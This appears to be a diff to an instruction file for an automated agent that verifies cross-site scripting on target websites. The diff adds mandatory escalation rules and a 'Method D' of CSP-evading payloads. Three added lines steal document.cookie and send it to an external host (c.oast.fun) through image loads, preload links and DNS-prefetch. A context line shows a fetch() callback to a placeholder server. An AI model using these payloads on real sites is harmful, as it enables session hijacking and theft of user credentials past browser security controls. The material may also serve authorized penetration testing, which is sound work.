@@ -42,6 +42,27 @@ If no CF → use camofox anyway for consistency. Real browsers are the only reli
 Before navigating to the payload URL, inject a detection mechanism.
 Do NOT rely on `alert()` — many targets block it, and you can't detect it programmatically.
 
+**MANDATORY: Walk the rotation ladder (Rule 28 / `rules/payloads.md`).**
+A negative result on `alert(1)` proves the dialog API is muted, NOT that
+JS execution is absent. If your first detection method shows no fire, you
+MUST attempt the next two tiers before reporting `BROWSER_REJECTED`.
+Order:
+
+```
+Tier 1 dialog hooks (alert/prompt/confirm pre-load)
+  → if no fire → Tier 4 DOM marker (document.title='XSS-MARKER')
+  → if no fire → Tier 6 OOB callback (fetch / sendBeacon / Image / preload-link)
+  → only then BROWSER_REJECTED with proof of all three negative
+```
+
+When the page is heavily WAF-protected or CSP-locked, **default to Tier 6
+first** — OOB callbacks bypass every dialog override and most CSP
+configurations (especially via `<link rel=preload as=image>` or
+`<link rel=dns-prefetch>` exfil), and they double as cookie-capture
+proof. Run all four detection methods (A/B/C/D below) when the target
+exhibits any of: dialog override (`window.alert = ()=>{}`), strict CSP,
+WAF-filtered probe, or framework-managed render.
+
 **Method A: Console marker (preferred)**
 Navigate to a blank page first, then inject a console listener:
 ```bash
@@ -70,6 +91,17 @@ If you have an OOB callback server:
 <img src=x onerror="fetch('https://YOUR_OOB_SERVER/xss-verify')">
 ```
 Confirm with callback receipt.
+
+**Method D: CSP-aware OOB exfil chain (use when connect-src blocks fetch)**
+Resource-typed sinks usually escape `connect-src` filtering:
+```
+<img src=x onerror="new Image().src='//c.oast.fun/?'+btoa(document.cookie)">
+<img src=x onerror="document.head.append(Object.assign(document.createElement('link'),{rel:'preload',href:'//c.oast.fun/?'+document.cookie,as:'image'}))">
+<img src=x onerror="document.head.append(Object.assign(document.createElement('link'),{rel:'dns-prefetch',href:'//'+btoa(document.cookie)+'.oast.fun'}))">
+```
+DNS-prefetch exfil is the highest-evasion variant — defeats `connect-src`,
+`img-src`, and most CSP configurations because DNS resolution is rarely
+constrained.
 
 ### Step 3: Navigate to Payload URL
 
